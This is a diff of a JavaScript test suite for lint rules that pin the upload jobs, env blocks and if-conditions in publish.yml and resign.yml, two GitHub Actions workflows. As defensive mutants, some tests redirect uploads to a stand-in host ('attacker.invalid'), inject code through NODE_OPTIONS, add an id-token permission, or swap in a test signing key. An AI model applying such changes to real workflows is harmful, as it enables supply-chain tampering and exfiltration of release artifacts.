+  test('C-WF13 refuses a run before the wait step (setup-node with a run)', () => refuses('C-WF13', [up('publish.yml', '          node-version: 24.15.0\n', '          node-version: 24.15.0\n        env:\n          R2_BUCKET: ${{ vars.R2_BUCKET }}\n')], /^publish\.yml job upload step 3: must be exactly Set up Node/));
+
+  // The whole upload job is pinned (UPLOAD_JOB, UPLOAD_STEPS), and so is every job's env (JOB_ENVS): a change anywhere in it fails,
+  // not only the fields an earlier mutant reached. rr209: build signs a production head and upload sends it with a test key, while
+  // every rule but C-WF13 passes.
+  const PIN_RE = (F, k) => new RegExp(`^${F} job upload step ${k}: (".*"|null) sha256 [0-9a-f]{64}, pinned ".*" sha256 [0-9a-f]{64} \\(a changed upload job`);
+  const BUILD_TARGET = { file: 'publish.yml', job: 'build', from: '      TARGET: ${{ inputs.target }}\n', to: '      TARGET: production\n' };
+  const UPLOAD_KEY = up('publish.yml', '--target "$TARGET" --repair', '--target production --key "$RUNNER_TEMP/in/test.pub" --repair');
+  test('C-WF13 alone refuses rr209: build targets production and upload verifies with the run\'s test key', () => onlyC13([BUILD_TARGET, UPLOAD_KEY], [/^publish\.yml job build: env must be exactly/, PIN_RE('publish\\.yml', 13)]));
+  test('C-WF13 alone refuses another TARGET in publish.yml build\'s env', () => onlyC13([BUILD_TARGET], /^publish\.yml job build: env must be exactly \{"TARGET":"\$\{\{ inputs\.target \}\}","REPAIR":"\$\{\{ inputs\.repair \}\}"\}/));
+  test('C-WF13 alone refuses --key on publish.yml\'s upload run', () => onlyC13([UPLOAD_KEY], PIN_RE('publish\\.yml', 13)));
+  test('C-WF13 alone refuses --prefix on resign.yml\'s upload run', () => onlyC13([up('resign.yml', 'upload.mjs --resign --in', 'upload.mjs --resign --prefix https://attacker.invalid/v1/ --in')], PIN_RE('resign\\.yml', 12)));
+  test('C-WF13 alone refuses another artifact name on publish.yml\'s Download the head', () => onlyC13([up('publish.yml', '          name: head\n', '          name: catalog\n')], PIN_RE('publish\\.yml', 7)));
+  for (const [f, id, from, to] of [
+    ['publish.yml', 'sign', '      HEAD_COMMENT: ${{ needs.build.outputs.head_comment }}\n', '      HEAD_COMMENT: eve-cyno-index v1\n'],
+    ['publish.yml', 'sign-test', '      HEAD_SHA256: ${{ needs.build.outputs.head_sha256 }}\n', '      HEAD_SHA256: ${{ needs.build.outputs.head_comment }}\n'],
+    ['publish.yml', 'verify', '      TARGET: ${{ inputs.target }}\n', '      TARGET: production\n'],
+    ['publish.yml', 'build', '      REPAIR: ${{ inputs.repair }}\n', '      REPAIR: ${{ inputs.repair }}\n      NODE_OPTIONS: --import=./x.mjs\n'],
+    ['resign.yml', 'sign', '      HEAD_SHA256: ${{ needs.head.outputs.head_sha256 }}\n', '      HEAD_SHA256: ${{ needs.check.outputs.needed }}\n'],
+    ['resign.yml', 'head', '    timeout-minutes: 120\n', '    timeout-minutes: 120\n    env:\n      TARGET: test\n'],
+    ['resign.yml', 'check', '    timeout-minutes: 30\n', '    timeout-minutes: 30\n    env:\n      TARGET: test\n'],
+  ]) {
+    test(`C-WF13 refuses a changed env on ${f} ${id}`, () => refuses('C-WF13', [{ file: f, job: id, from, to }], new RegExp(`^${f.replace('.', '\\.')} job ${id}: env must be exactly`)));
+  }
+  for (const f of ['publish.yml', 'resign.yml']) {
+    const F = f.replace('.', '\\.');
+    const HEAD_RE = new RegExp(`^${F} job upload: must be exactly \\{.*\\} apart from its steps \\(a changed upload job`);
+    test(`C-WF13 refuses a permission more on ${f} upload`, () => refuses('C-WF13', [up(f, '      actions: read\n', '      actions: read\n      id-token: write\n')], HEAD_RE));
+    test(`C-WF13 refuses another environment on ${f} upload`, () => refuses('C-WF13', [up(f, '    environment: mirror\n', '    environment: index\n')], HEAD_RE));
+    test(`C-WF13 refuses needs written as a list on ${f} upload`, () => refuses('C-WF13', [up(f, `    needs: ${f === 'publish.yml' ? 'build' : 'head'}\n`, `    needs: [${f === 'publish.yml' ? 'build' : 'head'}]\n`)], HEAD_RE));
+    test(`C-WF13 refuses a step more in ${f} upload`, () => refuses('C-WF13', [up(f, '      - name: Check the head again\n', '      - name: Note\n        run: echo note\n\n      - name: Check the head again\n')], new RegExp(`^${F} job upload: ${f === 'publish.yml' ? 14 : 13} steps, the pinned list has ${f === 'publish.yml' ? 13 : 12} \\(a changed upload job`)));
+  }
+  // Every key and every value of every upload step, one at a time, in memory: each change fails that step's pin.
+  test('C-WF13 refuses a change to any key or value of any upload step', () => {
+    let n = 0;
+    const paths = (v, at = []) => (typeof v === 'string' ? [[...at, null]]
+      : Array.isArray(v) ? v.flatMap((x, i) => paths(x, [...at, i]))
+        : Object.entries(v).flatMap(([k, x]) => [[...at, { key: k }], ...paths(x, [...at, k])]));
+    for (const f of ['publish.yml', 'resign.yml']) {
+      const F = f.replace('.', '\\.');
+      real.wf[f].doc.jobs.upload.steps.forEach((step, k) => {
+        for (const at of paths(step)) {
+          const doc = structuredClone(real.wf[f].doc);
+          let node = doc.jobs.upload.steps[k];
+          for (const seg of at.slice(0, -2)) node = node[seg];
+          const last = at[at.length - 1];
+          if (last === null) {
+            const parent = at.length > 1 ? at[at.length - 2] : null;
+            if (parent === null) continue;
+            node[parent] = `${node[parent]}x`;
+          } else {
+            if (at.length > 1) node = node[at[at.length - 2]];
+            node[`${last.key}x`] = node[last.key];
+            delete node[last.key];
+          }
+          const ws = { ...real, wf: { ...real.wf, [f]: { ...real.wf[f], doc } } };
+          const problems = RULES['C-WF13'](ws);
+          assert.ok(problems.some((p) => PIN_RE(F, k + 1).test(p)), `${f} upload step ${k + 1} ${JSON.stringify(at)}: ${JSON.stringify(problems)}`);
+          n += 1;
+        }
+      });
+    }
+    assert.equal(n, 189, `${n} mutants, expected 189 (one per key and value of the 25 upload steps)`);
+  });
 });
 
 describe('C-WF11 no reviewer is written in the repository; it is read from the environments', () => {
@@ -500,7 +660,7 @@ describe('C-WF12 a job after a job that can be skipped carries its own if', () =
   const VERIFY_IF_LINE = "    if: ${{ !cancelled() && needs.upload.result == 'success' }}\n";
   const verify = (from, to) => [{ file: 'publish.yml', job: 'verify', from, to }];
   test('C-WF12 the real workflows pass', () => assert.deepEqual(RULES['C-WF12'](real), []));
-  test('C-WF12 refuses verify without if (one of sign and sign-test is skipped in every run)', () => refuses('C-WF12', verify(VERIFY_IF_LINE, ''), [/^publish\.yml job verify: no if, so GitHub skips it whenever sign, sign-test or upload is skipped/, /^publish\.yml job verify: needs must be exactly \[upload\]/]));
+  test('C-WF12 refuses verify without if (one of sign and sign-test is skipped in every run)', () => refuses('C-WF12', verify(VERIFY_IF_LINE, ''), [/^publish\.yml job verify: no if, so GitHub skips it whenever upload is skipped/, /^publish\.yml job verify: needs must be exactly \[upload\]/]));
   test('C-WF12 refuses verify with if: false', () => refuses('C-WF12', verify(VERIFY_IF_LINE, '    if: false\n'), [/^publish\.yml job verify: if must have !cancelled\(\) as a top-level && term/, /if does not require needs\.upload\.result == 'success'/]));
   test('C-WF12 refuses verify with if: success()', () => refuses('C-WF12', verify(VERIFY_IF_LINE, '    if: success()\n'), [/^publish\.yml job verify: if calls success\(\)/, /^publish\.yml job verify: if must have !cancelled\(\)/]));
   test('C-WF12 refuses verify with an || around !cancelled()', () => refuses('C-WF12', verify(VERIFY_IF_LINE, "    if: ${{ !cancelled() && needs.upload.result == 'success' || inputs.repair }}\n"), /^publish\.yml job verify: if must have !cancelled\(\) as a top-level && term/));
@@ -523,7 +683,8 @@ describe('C-WF12 a job after a job that can be skipped carries its own if', () =
   }
   test('C-WF12 refuses an if with text outside its ${{ }} (GitHub reads it as a string, always true)', () => refuses('C-WF12', review("${{ needs.verify-vendor.result == 'success' && !cancelled() && 'x' }} && ${{ 'y' }}"), /^check\.yml job review: if is not one expression/));
   test('C-WF12 reads a pinned if other than upload\'s term by term (resign.yml head after a check that can be skipped)', () => refuses('C-WF12', [{ file: 'resign.yml', job: 'check', from: '    timeout-minutes: 30\n', to: "    timeout-minutes: 30\n    if: ${{ github.event_name == 'schedule' }}\n" }], [/^resign\.yml job head: if must have !cancelled\(\) as a top-level && term/, /^resign\.yml job head: if does not require needs\.check\.result == 'success' as a top-level && term/]));
-  test('C-WF12 reads upload\'s if term by term once it is not its pin', () => refuses('C-WF12', [{ file: 'publish.yml', job: 'upload', from: "(inputs.target == 'production' && needs.sign.result == 'success')", to: "(inputs.target == 'production' && needs.sign.result == 'success' || true)" }], /^publish\.yml job upload: if does not require needs\.sign\.result == 'success' as a top-level && term/));
+  // No if is taken whole any more: upload after sign and sign-test (the old needs) is read term by term like any job.
+  test('C-WF12 reads upload\'s if term by term when it needs a sign job', () => refuses('C-WF12', [{ file: 'publish.yml', job: 'upload', from: '    needs: build\n', to: '    needs: [build, sign, sign-test]\n' }], [/^publish\.yml job upload: if does not require needs\.sign\.result == 'success' as a top-level && term/, /^publish\.yml job upload: if does not require needs\.sign-test\.result == 'success' as a top-level && term/]));
 });
 
 describe('C-WF8, C-WF10, C-WF12 a pinned if is compared as written: GitHub never trims it', () => {
